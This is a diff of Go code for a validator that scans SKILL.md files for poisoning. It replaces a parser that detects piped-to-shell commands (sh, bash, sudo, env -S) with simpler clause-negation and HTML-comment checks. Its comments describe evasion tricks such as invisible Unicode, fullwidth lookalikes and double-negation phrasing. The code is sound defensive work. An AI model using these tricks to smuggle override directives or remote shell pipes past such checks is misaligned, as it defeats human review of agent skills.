-) (endPos int, matchedShell bool, onlyEnvPrefix bool, endedDoubleDash bool) {
-	if depth > 4 {
-		return 0, false, false, false
-	}
-	n := len(s)
-	// Skip leading horizontal whitespace and synthetic fenced '\f' right after `|` / `|&`.
-	for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r' || s[pos] == '\f') {
-		pos++
-	}
-	const (
-		stageStart = iota
-		stageWrapperArgs
-	)
-	state := stageStart
-	curWrapper := ""
-	if startAsEnv {
-		state = stageWrapperArgs
-		curWrapper = "env"
-	}
-	wrapperFlagsDone := false
-	wrapperPosArgs := 0
-
-	type visitedEntry struct {
-		pos int
-		bit uint32
-	}
-	var visited []visitedEntry
-	markVisitedFailed := func() {
-		if memo == nil || len(visited) == 0 {
-			return
-		}
-		if memo.failedMask == nil {
-			memo.failedMask = make([]uint32, n)
-		}
-		for _, v := range visited {
-			memo.failedMask[v.pos] |= v.bit
-		}
-	}
-
-	for pos < n {
-		// Inside a pipeline stage, stop at line/command boundaries.
-		for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r') {
-			pos++
-		}
-		if pos >= n {
-			break
-		}
-		ch := s[pos]
-		if ch == '\n' || ch == '\f' || ch == ';' || ch == '|' || ch == ')' {
-			markVisitedFailed()
-			return 0, false, false, false
-		}
-		// Check 23-bit failedMask BEFORE grouping/redirection/word consumption so all
-		// 23 existing states remain an exact bijection and repeated grouping/redirections
-		// memoize in strict O(N).
-		stateBit := shellStageStateBit(state, curWrapper, wrapperFlagsDone, wrapperPosArgs)
-		if memo != nil && memo.failedMask != nil && (memo.failedMask[pos]&stateBit) != 0 {
-			markVisitedFailed()
-			return 0, false, false, false
-		}
-		if memo != nil {
-			visited = append(visited, visitedEntry{pos: pos, bit: stateBit})
-		}
-
-		// Handle leading POSIX subshell/command grouping (`(sh)`, `{ sh; }`) at stageStart.
-		if state == stageStart {
-			if ch == '(' {
-				pos++
-				for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r' || s[pos] == '\f') {
-					pos++
-				}
-				continue
-			}
-			if ch == '{' && (pos+1 >= n || s[pos+1] == ' ' || s[pos+1] == '\t' || s[pos+1] == '\r' || s[pos+1] == '\f') {
-				pos++
-				for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r' || s[pos] == '\f') {
-					pos++
-				}
-				continue
-			}
-		} else if ch == '(' {
-			markVisitedFailed()
-			return 0, false, false, false
-		}
-
-		// Handle leading POSIX/Bash redirections (`2>/dev/null`, `>/dev/null`, `&>/dev/null`, `2>&1`).
-		if redirEnd, isRedir, redirOK := tryConsumeShellRedirection(s, pos, memo); isRedir {
-			if !redirOK {
-				markVisitedFailed()
-				return 0, false, false, false
-			}
-			pos = redirEnd
-			continue
-		}
-		if ch == '&' {
-			markVisitedFailed()
-			return 0, false, false, false
-		}
-
-		// Fast-path O(1) skip for previously-scanned long shell words (>64 bytes)
-		// starting at quote-parity-0 positions inside the same word.
-		wordStart := pos
-		var tok string
-		var nextPos int
-		var ok bool
-		if memo != nil && memo.wordEndMemo != nil && memo.wordEndMemo[wordStart] > 0 {
-			nextPos = memo.wordEndMemo[wordStart] - 1
-			ok = nextPos > wordStart
-			if ok {
-				if isEnvAssignPrefixInSlice(s, wordStart, nextPos) {
-					tok = "A=1"
-				} else {
-					// Only the tail after the last '/' (within the final 64 bytes before nextPos)
-					// can match a shell or wrapper basename; clamp first so both LastIndexByte and
-					// nextShellWord are strictly O(1) (<= 64 bytes).
-					tailStart := wordStart
-					if nextPos-tailStart > 64 {
-						tailStart = nextPos - 64
-					}
-					if slash := strings.LastIndexByte(s[tailStart:nextPos], '/'); slash >= 0 {
-						tailStart = tailStart + slash + 1
-					}
-					tok, _, ok = nextShellWord(s[:nextPos], tailStart, nil)
-				}
-			}
-		} else {
-			tok, nextPos, ok = nextShellWord(s, wordStart, memo)
-		}
-		if !ok || tok == "" {
-			markVisitedFailed()
-			return 0, false, false, false
-		}
-		pos = nextPos
-
-		if state == stageStart {
-			if isShellEnvAssignment(tok) {
-				continue
-			}
-		} else {
-			if !wrapperFlagsDone && tok == "--" {
-				wrapperFlagsDone = true
-				continue
-			}
-			if !wrapperFlagsDone && curWrapper == "env" && tok == "-" {
-				continue
-			}
-			if !wrapperFlagsDone && strings.HasPrefix(tok, "--") {
-				if curWrapper == "env" {
-					if tok == "--split-string" {
-						for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r') {
-							pos++
-						}
-						splitArg, argEnd, argOK := nextShellWord(s, pos, memo)
-						if !argOK {
-							markVisitedFailed()
-							return 0, false, false, false
-						}
-						pos = argEnd
-						matched, onlyEnv, endedDD := parsePostPipeEnvSplit(splitArg, depth+1)
-						if matched {
-							return pos, true, false, false
-						}
-						if onlyEnv {
-							wrapperFlagsDone = wrapperFlagsDone || endedDD
-							continue
-						}
-						markVisitedFailed()
-						return 0, false, false, false
-					}
-					if strings.HasPrefix(tok, "--split-string=") {
-						splitArg := tok[len("--split-string="):]
-						matched, onlyEnv, endedDD := parsePostPipeEnvSplit(splitArg, depth+1)
-						if matched {
-							return pos, true, false, false
-						}
-						if onlyEnv {
-							wrapperFlagsDone = wrapperFlagsDone || endedDD
-							continue
-						}
-						markVisitedFailed()
-						return 0, false, false, false
-					}
-				}
-				if wrapperLongFlagTakesArg(curWrapper, tok) {
-					for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r') {
-						pos++
-					}
-					if _, argEnd, argOK := nextShellWord(s, pos, memo); argOK {
-						pos = argEnd
-					} else {
-						markVisitedFailed()
-						return 0, false, false, false
-					}
-				}
-				continue
-			}
-			if !wrapperFlagsDone && len(tok) >= 2 && tok[0] == '-' && tok[1] != '-' {
-				// Exact POSIX getopt left-to-right walk over short-flag cluster, stopping
-				// at the first arg-taking option (attached arg vs next-word arg).
-				for j := 1; j < len(tok); j++ {
-					opt := tok[j]
-					if curWrapper == "env" && opt == 'S' {
-						var splitArg string
-						if j+1 < len(tok) {
-							splitArg = tok[j+1:]
-						} else {
-							for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r') {
-								pos++
-							}
-							var argEnd int
-							var argOK bool
-							splitArg, argEnd, argOK = nextShellWord(s, pos, memo)
-							if !argOK {
-								markVisitedFailed()
-								return 0, false, false, false
-							}
-							pos = argEnd
-						}
-						matched, onlyEnv, endedDD := parsePostPipeEnvSplit(splitArg, depth+1)
-						if matched {
-							return pos, true, false, false
-						}
-						if onlyEnv {
-							wrapperFlagsDone = wrapperFlagsDone || endedDD
-							break
-						}
-						markVisitedFailed()
-						return 0, false, false, false
-					}
-					if wrapperShortFlagTakesArg(curWrapper, opt) {
-						if j+1 == len(tok) {
-							for pos < n && (s[pos] == ' ' || s[pos] == '\t' || s[pos] == '\r') {
-								pos++
-							}
-							if _, argEnd, argOK := nextShellWord(s, pos, memo); argOK {
-								pos = argEnd
-							} else {
-								markVisitedFailed()
-								return 0, false, false, false
-							}
-						}
-						break
-					}
-				}
-				continue
-			}
-			if wrapperPosArgs > 0 {
-				wrapperPosArgs--
-				continue
-			}
-			if (curWrapper == "env" || curWrapper == "sudo") && isShellEnvAssignment(tok) {
-				continue
-			}
-			// Reached the wrapped command token.
-			state = stageStart
-			curWrapper = ""
-			wrapperFlagsDone = false
-		}
-
-		base := strings.TrimRight(shellCmdBaseName(tok), ".,:!?")
-		if isPOSIXShellName(base) {
-			return pos, true, false, false
-		}
-		if isShellWrapperName(base) {
-			state = stageWrapperArgs
-			curWrapper = base
-			wrapperFlagsDone = false
-			if base == "timeout" {
-				wrapperPosArgs = 1
-			} else {
-				wrapperPosArgs = 0
-			}
-			continue
-		}
-		markVisitedFailed()
-		return 0, false, false, false
-	}
-	if startAsEnv && state == stageWrapperArgs && curWrapper == "env" {
-		return pos, false, true, wrapperFlagsDone
-	}
-	markVisitedFailed()
-	return 0, false, false, false
-}
-
-func isEnvAssignPrefixInSlice(s string, start, end int) bool {
-	if start >= end {
+// isClauseNegated performs a bounded O(1) fail-closed clause-prohibitor check
+// within 120 bytes preceding matchStart (docs/intent.md 1.17: zero English NLP
+// grammar trees or double-negation inversion heuristics).
+func isClauseNegated(normLine string, matchStart int) bool {
+	if matchStart <= 0 {
 		return false
 	}
-	first := s[start]
-	if !((first >= 'a' && first <= 'z') || (first >= 'A' && first <= 'Z') || first == '_') {
-		return false
+	winStart := matchStart - clauseNegationWindowBytes
+	if winStart < 0 {
+		winStart = 0
 	}
-	for i := start + 1; i < end; i++ {
-		c := s[i]
-		if c == '=' {
-			return true
+	if winStart > 0 {
+		for winStart < matchStart && !utf8.RuneStart(normLine[winStart]) {
+			winStart++
 		}
-		if !((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') || (c >= '0' && c <= '9') || c == '_') {
-			return false
+		if winStart > 0 && isASCIIWordByte(normLine[winStart-1]) {
+			for winStart < matchStart && isASCIIWordByte(normLine[winStart]) {
+				winStart++
+			}
 		}
-	}
-	return false
-}
-
-func nextShellWord(s string, pos int, memo *shellStageMemo) (string, int, bool) {
-	n := len(s)
-	if pos >= n {
-		return "", pos, false
-	}
-	wordStart := pos
-	var b strings.Builder
-	var zeroPositions []int
-	started := false
-	for pos < n {
-		ch := s[pos]
-		if ch == ' ' || ch == '\t' || ch == '\r' || ch == '\n' || ch == '\f' ||
-			ch == ';' || ch == '|' || ch == '&' || ch == '<' || ch == '>' || ch == '(' || ch == ')' {
-			break
+		// Advance past any benign multi-word idiom ("Hard Bans", "Hard Ban", "never mind")
+		// straddling winStart so its trailing word ("Bans"/"Ban") cannot leak into window.
+		padStart := max(0, winStart-12)
+		for padStart > 0 && !utf8.RuneStart(normLine[padStart]) {
+			padStart--
 		}
-		if memo != nil && pos-wordStart >= 64 {
-			if len(zeroPositions) == 0 {
-				zeroPositions = append(zeroPositions, wordStart)
-			}
-			zeroPositions = append(zeroPositions, pos)
+		padEnd := min(len(normLine), winStart+12)
+		for padEnd < len(normLine) && !utf8.RuneStart(normLine[padEnd]) {
+			padEnd++
 		}
-		started = true
-		switch ch {
-		case '\'':
-			pos++
-			for pos < n && s[pos] != '\'' {
-				if s[pos] == '\n' {
-					return b.String(), pos, started
-				}
-				b.WriteByte(s[pos])
-				pos++
-			}
-			if pos < n && s[pos] == '\'' {
-				pos++
-			}
-		case '"':
-			pos++
-			for pos < n && s[pos] != '"' {
-				if s[pos] == '\n' {
-					return b.String(), pos, started
-				}
-				if s[pos] == '\\' && pos+1 < n && s[pos+1] != '\n' {
-					b.WriteByte(s[pos+1])
-					pos += 2
-					continue
-				}
-				b.WriteByte(s[pos])
-				pos++
-			}
-			if pos < n && s[pos] == '"' {
-				pos++
-			}
-		case '\\':
-			if pos+1 < n && s[pos+1] != '\n' {
-				b.WriteByte(s[pos+1])
-				pos += 2
-			} else {
-				pos++
-			}
-		default:
-			b.WriteByte(ch)
-			pos++
-		}
-	}
-	if memo != nil && len(zeroPositions) > 0 {
-		if memo.wordEndMemo == nil {
-			memo.wordEndMemo = make([]int, n)
-		}
-		// Record all quote-parity-0 positions (including early offsets [wordStart, wordStart+64)
-		// by walking the short prefix once) so subsequent anchors inside this long word jump in O(1).
-		wordEnd := pos
-		for p := wordStart; p < wordEnd && p < wordStart+64; {
-			if s[p] == '\'' || s[p] == '"' {
+		for _, m := range neverMindRE.FindAllStringIndex(normLine[padStart:padEnd], -1) {
+			if padStart+m[0] < winStart && padStart+m[1] > winStart {
+				winStart = min(matchStart, padStart+m[1])
 				break
 			}
-			memo.wordEndMemo[p] = wordEnd + 1
-			if s[p] == '\\' && p+1 < wordEnd {
-				p += 2
-				continue
+		}
+	}
+	window := normLine[winStart:matchStart]
+
+	// Slice to the immediate clause after the last hard boundary (`;`, `\n`, `!`, `?`,
+	// or sentence-ending `. ` — preserving dots inside URLs/paths like `example.com`).
+	clauseStart := 0
+	for i := len(window) - 1; i >= 0; i-- {
+		switch window[i] {
+		case ';', '\n', '!', '?':
+			clauseStart = i + 1
+		case '.':
+			if i+1 == len(window) || window[i+1] == ' ' {
+				clauseStart = i + 1
 			}
-			p++
 		}
-		for _, p := range zeroPositions {
-			memo.wordEndMemo[p] = wordEnd + 1
+		if clauseStart > 0 {
+			break
 		}
 	}
-	return b.String(), pos, started
-}
-
-func isShellEnvAssignment(tok string) bool {
-	eq := strings.IndexByte(tok, '=')
-	if eq <= 0 {
+	clause := window[clauseStart:]
+	if strings.TrimSpace(clause) == "" {
 		return false
 	}
-	first := tok[0]
-	if !((first >= 'a' && first <= 'z') || (first >= 'A' && first <= 'Z') || first == '_') {
-		return false
-	}
-	for i := 1; i < eq; i++ {
-		c := tok[i]
-		if !((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') || (c >= '0' && c <= '9') || c == '_') {
-			return false
-		}
-	}
-	return true
-}
 
-func shellCmdBaseName(tok string) string {
-	if slash := strings.LastIndexByte(tok, '/'); slash >= 0 {
-		tok = tok[slash+1:]
-	}
-	return strings.ToLower(tok)
-}
+	// Ignore benign idioms containing negation words ("never mind", "hard bans").
+	// Replace with "," (not " ") so removing the idiom cannot bridge adjacent words
+	// like "Without hard bans skip" or "Do hard bans not skip".
+	sanitized := neverMindRE.ReplaceAllString(clause, ",")
 
-func isPOSIXShellName(base string) bool {
-	switch base {
-	case "sh", "bash", "zsh", "dash", "ash", "ksh":
+	// Allow direct "without <gerund>" (e.g., "without weakening safety guards"),
+	// but not comma-separated "Without delay, skip ...".
+	if withoutDirectRE.MatchString(sanitized) {
 		return true
-	default:
+	}
+
+	// Locate the last direct prohibitor in the immediate clause.
+	prohibLocs := directProhibitorRE.FindAllStringIndex(sanitized, -1)
+	if len(prohibLocs) == 0 {
 		return false
 	}
+	lastProhibEnd := prohibLocs[len(prohibLocs)-1][1]
+
+	// Any affirmative override cue after the prohibitor cancels negation fail-closed.
+	afterProhib := sanitized[lastProhibEnd:]
+	return !affirmativeOverrideRE.MatchString(afterProhib)
 }
 
-func isShellWrapperName(base string) bool {
-	switch base {
-	case "sudo", "env", "command", "exec", "nohup", "doas", "nice", "timeout", "stdbuf", "setsid":
-		return true
-	default:
+func hasUnnegatedRuleMatch(normText string, rule antiPoisonRule, section string, inFence, disableNegation bool) bool {
+	if disableNegation {
+		return rule.pattern.MatchString(normText)
+	}
+	locs := rule.pattern.FindAllStringIndex(normText, -1)
+	if len(locs) == 0 {
 		return false
 	}
-}
-
-func wrapperShortFlagTakesArg(wrapper string, opt byte) bool {
-	switch wrapper {
-	case "sudo":
-		switch opt {
-		case 'u', 'g', 'C', 'D', 'R', 'T', 'h', 'p', 'r', 't', 'U':
+	gerundEligible := false
+	firstHardSep := -1
+	if rule.allowGerundInFM && !inFence && strings.EqualFold(section, "Domain Failure Modes & Anti-Patterns") {
+		gerundEligible = antiPatternGerundLeadRE.MatchString(normText) && !antiPatternPermissiveCueRE.MatchString(normText)
+		if gerundEligible {
+			if sep := hardClauseSepRE.FindStringIndex(normText); sep != nil {
+				firstHardSep = sep[0]
+			}
+		}
+	}
+	for _, loc := range locs {
+		if gerundEligible && (firstHardSep < 0 || loc[0] < firstHardSep) && gerundMatchLeadRE.MatchString(normText[loc[0]:loc[1]]) {
+			continue
+		}
+		if !isClauseNegated(normText, loc[0]) {
 			return true
 		}
-	case "env":
-		return opt == 'u' || opt == 'C'
-	case "doas":
-		return opt == 'u' || opt == 'C'
-	case "nice":
-		return opt == 'n'
-	case "timeout":
-		return opt == 'k' || opt == 's'
-	case "stdbuf":
-		return opt == 'i' || opt == 'o' || opt == 'e'
-	case "exec":
-		return opt == 'a'
 	}
 	return false
 }
 
-func wrapperLongFlagTakesArg(wrapper, flag string) bool {
-	switch wrapper {
-	case "sudo":
-		switch flag {
-		case "--user", "--group", "--chdir", "--host", "--prompt":
-			return true
-		}
-	case "env":
-		return flag == "--unset" || flag == "--chdir"
-	case "nice":
-		return flag == "--adjustment"
-	case "timeout":
-		return flag == "--kill-after" || flag == "--signal"
-	case "stdbuf":
-		return flag == "--input" || flag == "--output" || flag == "--error"
-	}
-	return false
-}
-
-// validateAntiPoisoning implements Gate E: a deterministic, strictly linear-time
-// static defense-in-depth guardrail against hidden Unicode spoofing, prompt
-// injection, Hard Ban / safety-guard weakening, and piped remote shell payloads
-// in tailored SKILL.md files. It is designed as a fast static safety net that
-// complements human/PR review for repo-stored skills — NOT a POSIX shell
-// interpreter or semantic English NLP firewall.
-//
-// HARD ARCHITECTURAL BLOCKER (Owner-Approved Non-Goal — enforce BEFORE starting work or triage):
-// Semantic English NLP heuristics — including double-negation inversions (e.g.
-// "Never block <payload>", "Won't delay or block <payload>", "Cease to block <payload>"),
-// multi-verb English grammar trees, and prose-nuance disambiguation — are explicitly
-// OUT OF SCOPE and BLOCKED in validate.go. Planners, implementers, reviewers, and
-// triagers MUST drop/reject such requests or findings as out-of-bar before work starts
-// unless the owner explicitly approves a design change (prefer simple fail-closed
-// structural invariants or human/PR review). See docs/intent.md and docs/configuration.md.
+// validateAntiPoisoning implements Gate E (docs/intent.md 1.17):
+//   - E1: Hidden/zero-width/BiDi/Tag Unicode detection on raw content + decoded frontmatter
+//   - E2: Fail-closed scan of all extracted HTML comments (negation disabled)
+//   - E3: Linear scan of physical lines, wrapped prose paragraphs, and decoded frontmatter scalars
 func validateAntiPoisoning(
 	content string,
 	allLines []string,
@@ -3059,178 +1944,50 @@ func validateAntiPoisoning(
 		addErr("hidden_unicode", "", "hidden Unicode Tag or supplemental variation selector character detected")
 	}
 
-	// Shared comment-aware rule scanner used across Gate E2, stripped-comment
-	// worklist, Gate E3 direct scans, and Gate E3 backtick transforms.
-	// Scope boundary (Option A): real unbackticked HTML comments on lines/blocks
-	// matching Gate E3 directives fail closed without negation or Failure-Modes
-	// gerund exemption, while backticked inline code spans (e.g. `` `<!-- stewardkit:start -->` ``)
-	// and standalone comments on non-directive lines remain unaffected.
+	// E2: Inspect all HTML comments (closed and unclosed trailing) fail-closed.
 	reportedComment := false
-	matchesRuleOnNorm := func(nr antiPoisonNormResult, rule antiPoisonRule, sec string, disableNeg, fenced bool) bool {
-		effDisableNeg := disableNeg || nr.hasRealHTMLComment
-		if nr.intact != "" && hasUnnegatedRuleMatchVariants(nr.intact, nr.stripped, rule, sec, effDisableNeg, fenced) {
-			return true
-		}
-		for _, viewText := range nr.straddleViews {
-			if hasUnnegatedRuleMatch(viewText, rule, sec, effDisableNeg, fenced) {
-				return true
-			}
-		}
-		return false
-	}
-	scanStrippedComments := func(bodies []string) {
-		if len(bodies) == 0 || reportedComment {
-			return
-		}
-		queue := make([]string, 0, len(bodies))
-		queue = append(queue, bodies...)
-		for len(queue) > 0 && !reportedComment {
-			body := queue[0]
-			queue = queue[1:]
-			nr := normalizeForAntiPoisonDetailed(body, false)
-			if len(nr.strippedComments) > 0 {
-				queue = append(queue, nr.strippedComments...)
-			}
-			if nr.intact == "" && len(nr.straddleViews) == 0 {
-				continue
-			}
-			for _, rule := range antiPoisonRules {
-				if rule.readOnlyOnly && !isReadOnlyDomain {
-					continue
-				}
-				if matchesRuleOnNorm(nr, rule, "", true, false) {
-					reportedComment = true
-					addErr("poisoned_comment", "", "HTML comment contains override or anti-weakening poisoning directive: "+rule.message)
-					break
-				}
-			}
-		}
-	}
-
-	// E2: Inspect ALL HTML comments (closed and unclosed trailing) line-by-line AND collapsed.
 	for _, commentBody := range extractAllHTMLComments(content) {
 		if reportedComment {
 			break
 		}
-		commentLines := splitFrontmatterLines(commentBody)
-		candidates := make([]string, 0, len(commentLines)+2)
-		candidates = append(candidates, commentLines...)
-		if len(commentLines) > 1 {
-			joined := strings.Join(commentLines, " ")
-			candidates = append(candidates, joined)
-			strippedLines := make([]string, 0, len(commentLines))
-			for _, cl := range commentLines {
-				t := strings.TrimLeft(cl, " \t")
-				for strings.HasPrefix(t, ">") {
-					t = strings.TrimLeft(t[1:], " \t")
-				}
-				t = listItemLeadRE.ReplaceAllString(t, "")
-				strippedLines = append(strippedLines, t)
-			}
-			if strippedJoined := strings.Join(strippedLines, " "); strippedJoined != joined {
-				candidates = append(candidates, strippedJoined)
-			}
+		norm := normalizeAntiPoisonText(commentBody)
+		if norm == "" {
+			continue
 		}
-		for _, cand := range candidates {
-			if reportedComment {
-				break
-			}
-			nr := normalizeForAntiPoisonDetailed(cand, false)
-			// Scan any nested synthesized comments (e.g. BMP-VS / fullwidth inner comments)
-			// BEFORE checking nr.intact == "" so comment-only candidates cannot erase payloads.
-			scanStrippedComments(nr.strippedComments)
-			if reportedComment {
-				break
-			}
-			if nr.intact == "" && len(nr.straddleViews) == 0 {
+		for _, rule := range antiPoisonRules {
+			if rule.readOnlyOnly && !isReadOnlyDomain {
 				continue
 			}
-			for _, rule := range antiPoisonRules {
-				if rule.readOnlyOnly && !isReadOnlyDomain {
-					continue
-				}
-				if matchesRuleOnNorm(nr, rule, "", true, false) {
-					reportedComment = true
-					addErr("poisoned_comment", "", "HTML comment contains override or anti-weakening poisoning directive: "+rule.message)
-					break
-				}
+			if hasUnnegatedRuleMatch(norm, rule, "", false, true) {
+				reportedComment = true
+				addErr("poisoned_comment", "", "HTML comment contains override or anti-weakening poisoning directive: "+rule.message)
+				break
 			}
 		}
 	}
 
-	// E3: Negation-aware scan across physical lines, wrapped logical blocks, and decoded frontmatter scalars.
+	// E3: Scan physical lines, wrapped prose paragraphs, and decoded frontmatter scalars.
 	reportedRule := make([]bool, len(antiPoisonRules))
-	scanNormalized := func(nr antiPoisonNormResult, sec string, disableNeg, fenced bool) {
-		scanStrippedComments(nr.strippedComments)
-		if nr.intact == "" && len(nr.straddleViews) == 0 {
+	scanText := func(rawText, sec string, inFence, disableNegation bool) {
+		norm := normalizeAntiPoisonText(rawText)
+		if norm == "" {
 			return
 		}
 		for rIdx, rule := range antiPoisonRules {
 			if reportedRule[rIdx] || (rule.readOnlyOnly && !isReadOnlyDomain) {
 				continue
 			}
-			if matchesRuleOnNorm(nr, rule, sec, disableNeg, fenced) {
+			if hasUnnegatedRuleMatch(norm, rule, sec, inFence, disableNegation) {
 				reportedRule[rIdx] = true
 				addErr(rule.code, sec, rule.message)
 			}
 		}
 	}
-	scanCandidate := func(rawText, sec string, disableNegation, isFencedBlock bool) {
-		if strings.TrimSpace(rawText) == "" {
-			return
-		}
-		folded := foldPoisonRunes(rawText, isFencedBlock)
-		nr := normalizeFoldedForAntiPoisonDetailed(folded, isFencedBlock)
-		effDisableNegation := disableNegation || nr.hasRealHTMLComment || (isFencedBlock && nr.crossLineObfuscated)
-		hasBacktick := strings.IndexByte(folded, '`') >= 0
-		if hasBacktick {
-			if isFencedBlock {
-				// Inside fenced code blocks, keep the shell-comment exemption strictly
-				// on unfolded ASCII-space/tab-trimmed rawText so non-ASCII whitespace
-				// (e.g. U+00A0 NBSP) or fullwidth `＃` / `／` cannot spoof `#` / `//`.
-				trimmed := strings.TrimLeft(rawText, " \t")
-				if !strings.HasPrefix(trimmed, "#") && !strings.HasPrefix(trimmed, "//") {
-					effDisableNegation = true
-				}
-			} else if hasProseShellExecLead(folded) || hasBacktickInsideDoubleQuotes(folded) {
-				effDisableNegation = true
-			}
-		}
-		scanNormalized(nr, sec, effDisableNegation, isFencedBlock)
-		// On lines containing closed backtick spans (`...`), ALWAYS run backtick
-		// transforms on `folded` (closing fullwidth `\uFF3C`/`\uFF40`/`\uFF02` and
-		// BMP-VS `\uFE00` desyncs) even when comment stripping emptied nr.intact:
-		// - In prose:
-		//   (1) blank closed backtick spans to `" "` so a negation cue trapped inside
-		//       backticks cannot negate a directive outside backticks;
-		//   (2) isolate closed spans containing standalone negation cues by appending `"; "`
-		//       after the closing backtick so dual-backtick splits cannot self-negate.
-		// - In non-comment fenced code: collapse POSIX shell single-backtick substitutions
-		//   BOTH outside closed comments AND independently inside each closed comment body
-		//   while preserving comment boundaries.
-		if hasBacktick {
-			if !isFencedBlock {
-				if outsideText, changed := replaceClosedBacktickSpans(folded, " "); changed {
-					scanNormalized(normalizeFoldedForAntiPoisonDetailed(outsideText, false), sec, effDisableNegation, false)
-				}
-				if !effDisableNegation {
-					if isolatedText, changed := isolateBacktickSpanNegations(folded); changed {
-						scanNormalized(normalizeFoldedForAntiPoisonDetailed(isolatedText, false), sec, false, false)
-					}
-				}
-			} else if effDisableNegation {
-				if collapsedText, changed := collapseFencedBackticksPreservingComments(folded); changed {
-					scanNormalized(normalizeFoldedForAntiPoisonDetailed(collapsedText, true), sec, true, true)
-				}
-			}
-		}
-	}
 
+	inComment := false
 	for i, rawLine := range allLines {
-		// Strip any literal form-feed byte so untrusted `\f` on a single physical
-		// line can never masquerade as a synthetic fenced line separator.
-		if strings.IndexByte(rawLine, '\f') >= 0 {
-			rawLine = strings.ReplaceAll(rawLine, "\f", " ")
+		if i == bodyStartLine {
+			inComment = false
 		}
 		sec := ""
 		inFence := false
@@ -3243,1764 +2000,27 @@ func validateAntiPoisoning(
 				inFence = bodyLineInFence[bi]
 			}
 		}
-		scanCandidate(rawLine, sec, false, inFence)
+		lineToScan := rawLine
+		if !inFence {
+			var nextComment bool
+			lineToScan, nextComment = stripHTMLCommentsFromLine(rawLine, inComment)
+			inComment = nextComment
+		} else {
+			inComment = false
+		}
+		scanText(lineToScan, sec, inFence, false)
 	}
 
-	for _, blk := range buildLogicalWrappedBlocks(allLines, bodyStartLine, bodyLineInFence, bodyLineSection) {
-		// Inside multi-line fenced code blocks, physical lines are separated by synthetic '\f'
-		// (cutting off cross-line negation via hardClauseBoundaryRE while disabling negation
-		// whenever a matched payload spans '\f', a `\`-continuation chain is active, or
-		// cross-line HTML/link obfuscation stripped a '\f').
-		scanCandidate(blk.text, blk.section, blk.disableNegation, blk.inFence)
+	for _, blk := range buildWrappedParagraphs(allLines, bodyStartLine, bodyLineInFence, bodyLineSection) {
+		scanText(blk.text, blk.section, false, false)
 	}
 
 	for _, dv := range decodedFrontmatterValues {
-		dvLines := splitFrontmatterLines(dv)
-		for _, l := range dvLines {
-			scanCandidate(l, "", false, false)
+		for _, l := range splitFrontmatterLines(dv) {
+			scanText(l, "", false, false)
 		}
-		if len(dvLines) > 1 {
-			scanCandidate(strings.Join(dvLines, " "), "", false, false)
+		if strings.ContainsRune(dv, '\n') {
+			scanText(dv, "", false, false)
 		}
 	}
-}
-
-func foldPoisonRunes(input string, keepFormFeed bool) string {
-	var b strings.Builder
-	b.Grow(len(input))
-	for _, r := range input {
-		// Strip BMP variation selectors and invisible/bidi/tag/soft-hyphen obfuscation runes.
-		switch {
-		case r == '\f' && keepFormFeed:
-			b.WriteByte('\f')
-		case (r >= 0xFE00 && r <= 0xFE0F) ||
-			r == 0x00AD || r == 0x034F || r == 0x180E ||
-			(r >= 0x200B && r <= 0x200F) || r == 0x061C ||
-			(r >= 0x202A && r <= 0x202E) ||
-			(r >= 0x2060 && r <= 0x2069) ||
-			r == 0xFEFF ||
-			(r >= 0xE0000 && r <= 0xE01EF):
-			continue
-		case r >= 0xFF01 && r <= 0xFF5E:
-			// Fold Fullwidth ASCII (U+FF01..U+FF5E -> ASCII).
-			b.WriteByte(byte(r - 0xFEE0))
-		case unicode.IsSpace(r):
-			// Normalize all Unicode whitespace (NBSP, thin space, ideographic space, tabs) to ASCII space.
-			b.WriteByte(' ')
-		default:
-			b.WriteRune(r)
-		}
-	}
-	return b.String()
-}
-
-// hasProseShellExecLead strips any sequence of Markdown blockquote (`>`) and
-// list-item (`-`, `*`, `+`, `1.`, `1)`) prefixes in O(N) and tests whether the
-// remaining prose line starts with a shell command (`:`, `echo`, `printf`,
-// `true`, or `VAR=...`) that executes backtick command substitutions.
-func hasProseShellExecLead(s string) bool {
-	i := 0
-	n := len(s)
-	for i < n {
-		for i < n && (s[i] == ' ' || s[i] == '\t') {
-			i++
-		}
-		if i >= n {
-			return false
-		}
-		if s[i] == '>' {
-			i++
-			continue
-		}
-		if (s[i] == '-' || s[i] == '*' || s[i] == '+') && i+1 < n && (s[i+1] == ' ' || s[i+1] == '\t') {
-			i += 2
-			continue
-		}
-		if s[i] >= '0' && s[i] <= '9' {
-			j := i
-			for j < n && s[j] >= '0' && s[j] <= '9' {
-				j++
-			}
-			if j+1 < n && (s[j] == '.' || s[j] == ')') && (s[j+1] == ' ' || s[j+1] == '\t') {
-				i = j + 2
-				continue
-			}
-		}
-		break
-	}
-	return proseShellExecCmdRE.MatchString(s[i:])
-}
-
-type backtickRun struct {
-	start  int
-	end    int
-	length int
-}
-
-type closedBacktickSpan struct {
-	start      int
-	innerStart int
-	innerEnd   int
-	end        int
-}
-
-// indexBacktickRuns collects all contiguous backtick runs in s and groups their
-// indices by run length in a single O(N) pass.
-func indexBacktickRuns(s string) ([]backtickRun, map[int][]int) {
-	var runs []backtickRun
-	var byLen map[int][]int
-	n := len(s)
-	for i := 0; i < n; {
-		if s[i] != '`' {
-			i++
-			continue
-		}
-		j := i + 1
-		for j < n && s[j] == '`' {
-			j++
-		}
-		runLen := j - i
-		idx := len(runs)
-		runs = append(runs, backtickRun{start: i, end: j, length: runLen})
-		if byLen == nil {
-			byLen = make(map[int][]int)
-		}
-		byLen[runLen] = append(byLen[runLen], idx)
-		i = j
-	}
-	return runs, byLen
-}
-
-// findClosedBacktickSpans locates all closed CommonMark inline code spans in
-// strict O(N) time (even on 32 KiB of distinct unmatched backtick run lengths),
-// honoring both S5-F1 comment-precedence (skipping closed `<!-- ... -->` HTML
-// comments outside already-opened code spans) and CommonMark §2.4 backslash-
-// escaped opening backticks (§6.1 literal backslashes inside opened spans).
-func findClosedBacktickSpans(s string) []closedBacktickSpan {
-	if strings.IndexByte(s, '`') < 0 {
-		return nil
-	}
-	runs, byLen := indexBacktickRuns(s)
-	if len(runs) < 2 {
-		return nil
-	}
